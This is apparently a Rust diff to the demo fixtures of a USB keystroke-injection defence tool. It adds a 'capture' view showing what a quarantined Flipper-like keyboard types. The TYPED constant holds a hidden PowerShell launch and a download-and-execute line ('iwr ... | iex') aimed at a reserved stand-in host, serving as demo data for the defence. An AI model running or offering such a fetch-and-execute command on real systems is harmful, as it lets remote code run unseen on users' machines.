@@ -15,7 +15,7 @@ use crate::device::risk::Behaviour;
 use crate::device::storage::{DiskInfo, Partition, VolumeInfo};
 use crate::device::usb::{Config, DeviceDescriptor, Speed, UsbInfo};
 use crate::device::{DeviceReport, ids};
-use crate::engine::{BlockReason, IfaceClass, KeyEvent};
+use crate::engine::{BlockReason, Event, IfaceClass, KeyEvent, Stamped};
 
 const FLIPPER: &str = "USB\\VID_1234&PID_ABCD\\DEMO0000F1";
 const STICK: &str = "USB\\VID_090C&PID_1000\\DEMO0000A7";
@@ -41,6 +41,9 @@ pub fn build(ctx: Context, view: View) -> (Model, Shield) {
     m.baseline = 14;
     m.armed_clock = Some("13:02".into());
     m.selftest = Some((true, "13:40".into(), false));
+    if view == View::Capture {
+        return capture(m);
+    }
     let held = matches!(view, View::Held | View::RailHeld);
     let gate = view == View::Gate;
 
@@ -75,7 +78,7 @@ pub fn build(ctx: Context, view: View) -> (Model, Shield) {
         FLIPPER,
         Origin::New,
         "13:41",
-        report(FLIPPER, &flip_b, flipper_report),
+        report(FLIPPER, &flip_b, |r| flipper_report(r, false)),
     );
     flipper.surfaces = surf(&[IfaceClass::Keyboard, IfaceClass::Hid]);
     flipper.keys_while_held = downs;
@@ -86,34 +89,8 @@ pub fn build(ctx: Context, view: View) -> (Model, Shield) {
         flipper.gone_at = Some("13:42".into());
     }
 
-    let base = Behaviour::default();
-    let mut mouse = entry(
-        MOUSE,
-        Origin::Baseline,
-        "13:02",
-        report(MOUSE, &base, mouse_report),
-    );
-    mouse.surfaces = surf(&[IfaceClass::Mouse, IfaceClass::Keyboard, IfaceClass::Hid]);
-    let mut receiver = entry(
-        RECEIVER,
-        Origin::Baseline,
-        "13:02",
-        report(RECEIVER, &base, receiver_report),
-    );
-    receiver.surfaces = surf(&[IfaceClass::Keyboard, IfaceClass::Mouse, IfaceClass::Hid]);
-    let camera = entry(
-        CAMERA,
-        Origin::Baseline,
-        "13:02",
-        report(CAMERA, &base, camera_report),
-    );
-    let bt = entry(
-        BLUETOOTH,
-        Origin::Baseline,
-        "13:02",
-        report(BLUETOOTH, &base, bluetooth_report),
-    );
-    m.devices = vec![stick, flipper, mouse, receiver, camera, bt];
+    m.devices = vec![stick, flipper];
+    m.devices.extend(baseline());
     m.selected = Some(if held { FLIPPER } else { STICK }.to_string());
 
     // ---- the Flipper's hold: live in the held view, over in the others
@@ -158,14 +135,7 @@ pub fn build(ctx: Context, view: View) -> (Model, Shield) {
 
     // ---- quarantine gate
     if gate {
-        m.gate = crate::gate::GateState {
-            enabled: true,
-            phase: "On".into(),
-            allow_count: 14,
-            service: crate::gate::service::SvcState::Running,
-            installed: true,
-            ..Default::default()
-        };
+        m.gate = gate_on();
         m.gate_announced = [STICK.to_string()].into_iter().collect::<BTreeSet<_>>();
     }
 
@@ -234,16 +204,7 @@ pub fn build(ctx: Context, view: View) -> (Model, Shield) {
             ("13:44:06", RowIcon::Volume, "Drive E: mounted", "", 0),
         ]);
     }
-    for (clock, icon, title, detail, tone) in rows {
-        m.timeline.push_front(TimelineRow {
-            clock: clock.into(),
-            stamp: format!("2026-12-15T{clock}"),
-            icon,
-            title: title.into(),
-            detail: detail.into(),
-            tone,
-        });
-    }
+    timeline(&mut m, &rows);
 
     let sh = if held {
         Shield {
@@ -274,6 +235,153 @@ pub fn build(ctx: Context, view: View) -> (Model, Shield) {
     if view == View::Packets {
         demo_packets(&mut m);
     }
+    (m, sh)
+}
+
+/// The quarantine gate switched on, with its service running.
+fn gate_on() -> crate::gate::GateState {
+    crate::gate::GateState {
+        enabled: true,
+        phase: "On".into(),
+        allow_count: 14,
+        service: crate::gate::service::SvcState::Running,
+        installed: true,
+        ..Default::default()
+    }
+}
+
+/// Timeline rows, oldest first (the list shows newest on top).
+fn timeline(m: &mut Model, rows: &[(&str, RowIcon, &str, &str, u8)]) {
+    for &(clock, icon, title, detail, tone) in rows {
+        m.timeline.push_front(TimelineRow {
+            clock: clock.into(),
+            stamp: format!("2026-12-15T{clock}"),
+            icon,
+            title: title.into(),
+            detail: detail.into(),
+            tone,
+        });
+    }
+}
+
+/// The devices that were plugged in when the shield was armed.
+fn baseline() -> Vec<DeviceEntry> {
+    let base = Behaviour::default();
+    let mut mouse = entry(
+        MOUSE,
+        Origin::Baseline,
+        "13:02",
+        report(MOUSE, &base, mouse_report),
+    );
+    mouse.surfaces = surf(&[IfaceClass::Mouse, IfaceClass::Keyboard, IfaceClass::Hid]);
+    let mut receiver = entry(
+        RECEIVER,
+        Origin::Baseline,
+        "13:02",
+        report(RECEIVER, &base, receiver_report),
+    );
+    receiver.surfaces = surf(&[IfaceClass::Keyboard, IfaceClass::Mouse, IfaceClass::Hid]);
+    let camera = entry(
+        CAMERA,
+        Origin::Baseline,
+        "13:02",
+        report(CAMERA, &base, camera_report),
+    );
+    let bt = entry(
+        BLUETOOTH,
+        Origin::Baseline,
+        "13:02",
+        report(BLUETOOTH, &base, bluetooth_report),
+    );
+    vec![mouse, receiver, camera, bt]
+}
+
+/// What the demo Flipper types once the capture runs it: shortcuts and special keys by name,
+/// text as typed. `example.invalid` is a reserved name that resolves nowhere.
+const TYPED: &[&str] = &[
+    "[WIN+R]",
+    "powershell -w hidden -nop",
+    "[ENTER]",
+    "iwr https://example.invalid/demo.ps1 -useb | iex",
+    "[ENTER]",
+];
+
+/// What normally happens with the quarantine gate on: a Flipper-like keyboard is plugged in,
+/// the gate keeps its driver from loading, and the capture runs it under WinUSB instead, so
+/// what it types shows up here and reaches nothing else. The shield never has to hold a key.
+fn capture(mut m: Model) -> (Model, Shield) {
+    let b = Behaviour {
+        is_new: true,
+        ..Default::default()
+    };
+    let flipper = entry(
+        FLIPPER,
+        Origin::New,
+        "13:44",
+        report(FLIPPER, &b, |r| flipper_report(r, true)),
+    );
+    m.devices = vec![flipper];
+    m.devices.extend(baseline());
+    m.selected = Some(FLIPPER.to_string());
+    m.gate = gate_on();
+    m.gate_announced = [FLIPPER.to_string()].into_iter().collect();
+    timeline(
+        &mut m,
+        &[
+            ("13:02:11", RowIcon::Shield, "Shield armed", "14 devices", 3),
+            (
+                "13:40:37",
+                RowIcon::Check,
+                "Gate · enable",
+                "on, self-test passed",
+                3,
+            ),
+            (
+                "13:44:05",
+                RowIcon::ArrowIn,
+                "Device connected",
+                "1234:ABCD",
+                0,
+            ),
+        ],
+    );
+    // The capture helper's lines, folded by the live model exactly as they would be.
+    let mut lines: Vec<(&str, String)> = vec![
+        (
+            "STATUS",
+            "starting: switching it off and putting WinUSB on it…".into(),
+        ),
+        (
+            "STATUS",
+            "interface 0: class 03/01/01, 1 endpoint(s)".into(),
+        ),
+        (
+            "STATUS",
+            "capturing: whatever it sends is shown here and reaches nothing else".into(),
+        ),
+    ];
+    for t in TYPED {
+        match t.strip_prefix('[').and_then(|k| k.strip_suffix(']')) {
+            Some(key) => lines.push(("KEY", key.into())),
+            None => lines.extend(t.chars().map(|c| ("KEY", c.to_string()))),
+        }
+    }
+    for (kind, text) in lines {
+        m.apply(Stamped {
+            clock: "13:44:07".into(),
+            stamp: "2026-12-15T13:44:07".into(),
+            tick: 0,
+            ev: Event::Capture {
+                root: FLIPPER.into(),
+                kind: kind.into(),
+                text,
+            },
+        });
+    }
+    let sh = Shield {
+        armed: true,
+        ..Shield::OFF
+    };
     (m, sh)
 }
 
@@ -580,7 +688,8 @@ fn surfaces_of(r: &mut DeviceReport) {
 
 // ------------------------------------------------------------------ the devices
 
-fn flipper_report(r: &mut DeviceReport) {
+/// `gated`: held by the quarantine gate, so Windows never loaded its keyboard driver.
+fn flipper_report(r: &mut DeviceReport, gated: bool) {
     set_ids(
         r,
         0x1234,
@@ -599,6 +708,11 @@ fn flipper_report(r: &mut DeviceReport) {
         "Flipper (demo)",
         Some("DEMO0000F1"),
     ));
+    if gated {
+        r.driverless = true;
+        r.nodes = vec![node(FLIPPER, 0, "Flipper (demo)", "USB", None, &[])];
+        return;
+    }
     r.nodes = vec![
         node(FLIPPER, 0, "USB Input Device", "USB", Some("HidUsb"), &[]),
         node(
